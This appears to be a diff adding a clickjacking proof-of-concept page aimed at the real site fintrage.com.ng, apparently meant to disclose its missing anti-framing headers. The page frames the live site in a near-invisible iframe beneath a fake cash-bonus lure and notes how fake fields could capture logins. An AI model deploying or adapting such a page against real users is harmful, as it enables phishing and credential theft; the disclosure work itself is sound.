@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>⚠️ Clickjacking PoC — Fintrage</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #0a0a0a; color: #fff; overflow: hidden; }
+  .banner { position: fixed; top: 0; left: 0; right: 0; z-index: 10000; background: #dc2626; color: #fff; padding: 12px 20px; font-size: 13px; font-weight: 600; text-align: center; letter-spacing: .02em; }
+  .banner span { opacity: .8; font-weight: 400; }
+  .stage { position: relative; width: 100vw; height: 100vh; overflow: hidden; }
+  .fake-page { position: absolute; inset: 0; z-index: 10; background: linear-gradient(135deg, #0f172a 0%, #1e1b4b 100%); display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 40px; }
+  .fake-page .logo { font-size: 28px; font-weight: 800; letter-spacing: -.02em; margin-bottom: 8px; }
+  .fake-page .logo span { color: #3b82f6; }
+  .fake-page .tagline { color: #94a3b8; font-size: 14px; margin-bottom: 32px; }
+  .fake-page .prize { font-size: 42px; font-weight: 800; color: #22c55e; margin-bottom: 8px; text-align: center; }
+  .fake-page .sub { color: #94a3b8; font-size: 15px; margin-bottom: 32px; text-align: center; max-width: 400px; }
+  .fake-btn { background: #16a34a; color: #fff; border: none; padding: 18px 48px; font-size: 18px; font-weight: 700; border-radius: 12px; cursor: pointer; box-shadow: 0 8px 32px rgba(22,163,74,.4); animation: pulse 2s infinite; }
+  @keyframes pulse { 0%,100% { transform: scale(1); } 50% { transform: scale(1.03); } }
+  .fake-note { margin-top: 24px; color: #64748b; font-size: 12px; max-width: 420px; text-align: center; line-height: 1.6; }
+  /* The real site, framed. Positioned so the real Login button sits under the fake button. */
+  iframe { position: absolute; top: 0; left: 0; width: 100vw; height: 100vh; border: none; z-index: 1; opacity: 0.06; }
+  .hint { position: fixed; bottom: 16px; left: 50%; transform: translateX(-50%); z-index: 10001; background: #1e293b; border: 1px solid #334155; color: #cbd5e1; padding: 10px 20px; border-radius: 8px; font-size: 12px; max-width: 90vw; text-align: center; }
+  .hint strong { color: #f87171; }
+  .toggle { position: fixed; top: 56px; right: 16px; z-index: 10002; background: #1e293b; border: 1px solid #334155; color: #e2e8f0; padding: 8px 16px; border-radius: 8px; font-size: 12px; cursor: pointer; }
+  .toggle:hover { background: #334155; }
+</style>
+<link rel="stylesheet" href="demo-refine.css">
+</head>
+<body>
+<a class="cs-skip" href="#main">Skip to content</a>
+<a id="main"></a>
+<div class="banner">
+  ⚠️ CLICKJACKING PROOF-OF-CONCEPT — The real fintrage.com.ng is loaded in a transparent iframe below this fake page.
+  <span>(No X-Frame-Options / CSP frame-ancestors → the browser allows it.)</span>
+</div>
+
+<button class="toggle" onclick="toggleIframe()">👁 Toggle iframe visibility</button>
+
+<div class="stage">
+  <!-- ATTACKER'S FAKE PAGE (what the victim sees) -->
+  <div class="fake-page" id="fakePage">
+    <div class="logo">Fin<span>trage</span></div>
+    <div class="tagline">Trusted by thousands across Nigeria</div>
+    <div class="prize">₦50,000</div>
+    <div class="sub">You've been selected for a loyalty bonus. Click below to claim it now — offer expires in 10 minutes.</div>
+    <button class="fake-btn" onclick="this.textContent='Claiming...'">CLAIM MY BONUS</button>
+    <div class="fake-note">
+      In a real attack, the attacker positions the iframe so that this green button sits exactly on top of the real Fintrage <strong>"Login"</strong> button. The victim clicks the green button, and the real login modal opens — but the victim still thinks they're on the attacker's page. Credentials typed into the real form are captured by the real site but the attacker can also overlay fake fields.
+    </div>
+  </div>
+
+  <!-- THE REAL SITE, FRAMED -->
+  <iframe id="target" src="https://www.fintrage.com.ng/" title="Fintrage (framed)"></iframe>
+</div>
+
+<div class="hint">
+  <strong>Vulnerable:</strong> fintrage.com.ng returns no <code>X-Frame-Options</code> and no <code>CSP frame-ancestors</code>. Any website can embed it.
+</div>
+
+<script>
+  let visible = false;
+  function toggleIframe() {
+    visible = !visible;
+    const f = document.getElementById('target');
+    f.style.opacity = visible ? '1' : '0.06';
+    f.style.zIndex = visible ? '9999' : '1';
+    document.getElementById('fakePage').style.display = visible ? 'none' : 'flex';
+  }
+  // Report whether framing succeeded
+  document.getElementById('target').addEventListener('load', () => {
+    document.title = 'FRAMED OK — clickjacking possible';
+  });
+</script>
+</body>
+</html>
